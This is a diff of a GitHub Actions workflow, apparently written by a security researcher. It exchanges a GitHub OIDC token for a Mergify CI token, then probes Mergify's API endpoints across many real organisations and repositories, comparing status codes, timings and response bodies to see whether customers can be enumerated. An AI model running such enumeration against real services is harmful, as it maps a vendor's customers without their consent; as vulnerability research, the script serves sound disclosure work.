@@ -3,81 +3,34 @@ name: Mergify OIDC Enumeration Test
 on:
   workflow_dispatch:
 
-  permissions:
-    id-token: write
-      contents: read
+permissions:
+  id-token: write
+  contents: read
 
-    jobs:
-      test-enumeration:
-          runs-on: ubuntu-latest
-              steps:
-                - name: Get OIDC token and exchange for Mergify CI token
-                          run: |
-                            # Get GitHub OIDC token
-                                      OIDC_TOKEN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
-                                        "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=mergify" | jq -r '.value')
-                                      echo "Got OIDC token length: ${#OIDC_TOKEN}"
-
-                                      # Exchange for Mergify CI token
-                                      EXCHANGE=$(curl -sS -X POST https://api.mergify.com/v1/ci/oidc/exchange \
-                                        -H 'Content-Type: application/json' \
-                                        -d "{\"id_token\": \"$OIDC_TOKEN\"}")
-                                      echo "Exchange response: $EXCHANGE"
-
-                                      CI_TOKEN=$(echo "$EXCHANGE" | jq -r '.token // empty')
-                                      if [ -z "$CI_TOKEN" ]; then
-                                        echo "Failed to get CI token"
-                                        exit 1
-                                      fi
-                                      echo "Got CI token length: ${#CI_TOKEN}"
-
-                                      # Test customer enumeration: compare 403 vs 404
-                                      echo "=== ENUMERATION TEST ==="
-                                      for ORG_REPO in \
-                                        "aggelos-security-test/public-test" \
-                                        "mergifyio/mergify" \
-                                        "torvalds/linux" \
-                                        "microsoft/vscode" \
-                                        "datadog/datadog-agent" \
-                                        "facebook/react" \
-                                        "curl/curl" \
-                                        "zzznotreal99xyz/fakerepo" \
-                                        "elastic/elasticsearch" \
-                                        "hashicorp/terraform" \
-                                        "grafana/grafana" \
-                                        "kubernetes/kubernetes"; do
-                                        RESP=$(curl -sS -o /dev/null -w "%{http_code}|%{time_total}" \
-                                          -H "Authorization: Bearer $CI_TOKEN" \
-                                          -H "Accept: application/json" \
-                                          "https://api.mergify.com/v1/repos/$ORG_REPO/queues")
-                                        echo "$RESP | $ORG_REPO"
-                                      done
-
-                                      echo "=== ORG ENDPOINT TEST ==="
-                                      for ORG in \
-                                        "aggelos-security-test" \
-                                        "mergifyio" \
-                                        "torvalds" \
-                                        "microsoft" \
-                                        "datadog" \
-                                        "facebook" \
-                                        "zzznotreal99xyz" \
-                                        "elastic" \
-                                        "hashicorp" \
-                                        "grafana" \
-                                        "kubernetes"; do
-                                        RESP=$(curl -sS -o /dev/null -w "%{http_code}|%{time_total}" \
-                                          -H "Authorization: Bearer $CI_TOKEN" \
-                                          -H "Accept: application/json" \
-                                          "https://api.mergify.com/v1/orgs/$ORG/repositories")
-                                        echo "$RESP | $ORG"
-                                      done
-
-                                      # Also test with full response body for a few
-                                      echo "=== BODY COMPARISON ==="
-                                      for ORG in "mergifyio" "torvalds" "zzznotreal99xyz"; do
-                                        echo "--- $ORG ---"
-                                        curl -sS -H "Authorization: Bearer $CI_TOKEN" \
-                                          -H "Accept: application/json" \
-                                          "https://api.mergify.com/v1/repos/$ORG/linux/queues" -w "\nHTTP: %{http_code}\n"
-                                      done
+jobs:
+  test-enumeration:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Get OIDC token and test enumeration
+        run: |
+          OIDC_TOKEN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=mergify" | jq -r '.value')
+          echo "OIDC token length: ${#OIDC_TOKEN}"
+          EXCHANGE=$(curl -sS -X POST https://api.mergify.com/v1/ci/oidc/exchange -H 'Content-Type: application/json' -d "{\"id_token\": \"$OIDC_TOKEN\"}")
+          echo "Exchange: $EXCHANGE"
+          CI_TOKEN=$(echo "$EXCHANGE" | jq -r '.token // empty')
+          if [ -z "$CI_TOKEN" ]; then echo "No CI token"; exit 1; fi
+          echo "CI token length: ${#CI_TOKEN}"
+          echo "=== REPOS ENUMERATION ==="
+          for OR in aggelos-security-test/public-test mergifyio/mergify torvalds/linux microsoft/vscode datadog/datadog-agent facebook/react zzznotreal99xyz/fakerepo elastic/elasticsearch hashicorp/terraform grafana/grafana kubernetes/kubernetes; do
+            R=$(curl -sS -w "\n%{http_code}" -H "Authorization: Bearer $CI_TOKEN" -H "Accept: application/json" "https://api.mergify.com/v1/repos/$OR/queues")
+            CODE=$(echo "$R" | tail -1)
+            BODY=$(echo "$R" | head -1)
+            echo "$CODE | $OR | $BODY"
+          done
+          echo "=== ORGS ENUMERATION ==="
+          for O in aggelos-security-test mergifyio torvalds microsoft datadog facebook zzznotreal99xyz elastic hashicorp grafana kubernetes; do
+            R=$(curl -sS -w "\n%{http_code}" -H "Authorization: Bearer $CI_TOKEN" -H "Accept: application/json" "https://api.mergify.com/v1/orgs/$O/repositories")
+            CODE=$(echo "$R" | tail -1)
+            BODY=$(echo "$R" | head -1)
+            echo "$CODE | $O | $BODY"
+          done
